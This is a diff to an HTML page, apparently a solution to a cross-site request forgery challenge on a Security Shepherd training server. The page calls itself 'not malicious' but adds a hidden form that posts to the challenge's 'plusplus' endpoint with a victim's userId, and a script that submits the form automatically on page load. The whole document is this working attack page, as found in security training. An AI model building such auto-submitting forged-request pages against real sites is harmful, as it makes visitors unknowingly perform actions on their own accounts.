@@ -8,8 +8,15 @@
 <body>
   <h1>Very safe website !</h1>
   <p>Hello, this is  my new website, and it absolutely not malicious.</p>
-    <form action="https://secshep.isc.heia-fr.ch/user/csrfchallengetwo/plusplus" method="POST">
-      <input type="hidden" name="userId" value="fe009e27fa7c0c046abf0c36b89052826c42ca2b">
+    <form id="myForm"
+        action="https://secshep.isc.heia-fr.ch/user/csrfchallengetwo/plusplus?userId=fe009e27fa7c0c046abf0c36b89052826c42ca2b "
+        method="POST">
+        <input type="hidden" name="message" value="Hello">
     </form>
+    <script>
+      window.onload = function () {
+        document.getElementById("myForm").submit();
+      };
+    </script>
 </body>
 </html>
